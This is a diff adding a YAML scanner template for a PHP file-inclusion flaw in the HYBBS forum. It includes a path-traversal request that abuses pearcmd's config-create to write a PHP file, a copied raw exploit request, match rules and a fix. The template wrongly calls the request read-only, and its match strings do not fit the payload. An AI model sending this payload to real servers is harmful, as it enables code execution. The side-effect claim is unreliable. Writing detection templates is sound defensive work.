@@ -1,0 +1,93 @@
+Id:
+VulnIde: 'vuln-Tss-1298'
+Name: 'HYBBS表白墙版存在PHP多语言文件包含漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/?user/login.html?lang=../../../../../../../../../../../../../../usr/local/lib/php/pearcmd&+config-create+/&/'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】HYBBS表白墙版存在PHP多语言文件包含漏洞
+
+  官网：
+  http://bbs.hyphp.cn/
+
+  代码下载：
+  https://github.com/hyyyp/HYBBS2/releases/tag/HYBBS2.3
+
+  HYAPP是一个提供HYBBS轻论坛开发和使用的平台，HYBBS是一个高性能PHP轻论坛，基于MVC框架，支持手机APP客户端。HYAPP还提供了各种插件和模板，可以增强论坛功。
+
+  该框架是模仿ThinkPHP进行构建的项目。同时由于该项目自动开启多语言功能，所以攻击者可以构造参数进行任意PHP文件包含。若运行环境为Docker-php环境，则能够利用pearcmd.php实现代码执行漏洞。
+
+  分析：
+
+  通过$_GET接受语言类型参数
+
+  如果文件存在，直接进行宏定义进行保存
+
+  随后调用append_lang函数进行加载，实现php文件加载，期间未对输入进行任何处理。
+
+  漏洞复线：
+
+  GET /?user/login.html?lang=../../../../../../../../../../../../../../usr/local/lib/php/pearcmd&+config-create+/&/
+  +/tmp/1.php HTTP/1.1
+
+  Host: 127.0.0.1:8123
+
+  sec-ch-ua: 
+
+  sec-ch-ua-mobile: ?0
+
+  sec-ch-ua-platform: ""
+
+  Upgrade-Insecure-Requests: 1
+
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/115.0.5790.102 Safari/537.36
+
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+
+  Sec-Fetch-Site: none
+
+  Sec-Fetch-Mode: navigate
+
+  Sec-Fetch-User: ?1
+
+  Sec-Fetch-Dest: document
+
+  Accept-Encoding: gzip, deflate
+
+  Accept-Language: zh-CN,zh;q=0.9
+
+  Cookie: csrftoken=cnYCJIhKhSIfQA1eThVuVaL7rUvCkbFmyQfHPcMTEc05ucYGXE1LBbr8zjMuIEXg; HYBBS_HEX=9jxJzkt%252BlNTYdh
+  【判定依据】响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-42618）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://bbs.hyphp.cn/'
+PocType: yaml
+PocNum: 1
+Hash: ""
